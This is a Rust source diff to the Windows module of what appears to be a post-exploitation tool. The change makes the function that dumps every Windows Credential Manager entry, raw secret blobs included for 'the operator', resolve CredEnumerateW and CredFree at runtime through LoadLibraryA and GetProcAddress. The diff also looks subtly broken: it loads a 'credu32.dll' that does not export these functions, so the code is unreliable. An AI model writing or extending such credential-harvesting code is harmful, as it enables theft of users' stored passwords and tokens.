@@ -444,13 +444,9 @@ pub mod windows {
         pub fn GetCurrentProcess() -> *mut c_void;
         pub fn GetCurrentThread() -> *mut c_void;
         pub fn GetLastError() -> u32;
-        pub fn CredEnumerateW(
-            filter: *const u16,
-            flags: u32,
-            count: *mut u32,
-            credentials: *mut *mut *mut Credential,
-        ) -> i32;
-        pub fn CredFree(credentials: *mut c_void);
+        // CredEnumerateW / CredFree are resolved at load time in
+        // vault_credentials: there is no libcredu32.a in the
+        // mingw-w64 toolchains the windows target builds with.
         pub fn VirtualQueryEx(
             process: *mut c_void,
             address: *mut c_void,
@@ -833,10 +829,30 @@ pub mod windows {
     /// user ever connected to.  The blob is the material itself, so the
     /// record carries it when the operator asked for the raw value.
     pub fn vault_credentials() -> Result<Vec<crate::creds::Credential>, String> {
+        type CredEnumerate = unsafe extern "system" fn(
+            *const u16, u32, *mut u32, *mut *mut *mut Credential) -> i32;
+        type CredFreeFn = unsafe extern "system" fn(*mut c_void);
+        let credu32 = unsafe {
+            LoadLibraryA(b"credu32.dll\0".as_ptr() as *const c_char)
+        };
+        if credu32.is_null() {
+            return Err("post: could not load credu32.dll".to_string());
+        }
+        let enumerate_ptr = unsafe {
+            GetProcAddress(credu32, b"CredEnumerateW\0".as_ptr() as *const c_char)
+        };
+        let free_ptr = unsafe {
+            GetProcAddress(credu32, b"CredFree\0".as_ptr() as *const c_char)
+        };
+        if enumerate_ptr.is_null() || free_ptr.is_null() {
+            return Err("post: credential-manager exports missing".to_string());
+        }
+        let enumerate: CredEnumerate = unsafe { core::mem::transmute(enumerate_ptr) };
+        let cred_free: CredFreeFn = unsafe { core::mem::transmute(free_ptr) };
         let mut count: u32 = 0;
         let mut creds: *mut *mut Credential = std::ptr::null_mut();
         let ok = unsafe {
-            CredEnumerateW(
+            enumerate(
                 std::ptr::null(),
                 CRED_ENUMERATE_ALL_CREDENTIALS,
                 &mut count,
@@ -873,7 +889,7 @@ pub mod windows {
             }
             out.push(credential);
         }
-        unsafe { CredFree(creds as *mut c_void) };
+        unsafe { cred_free(creds as *mut c_void) };
         Ok(out)
     }
 
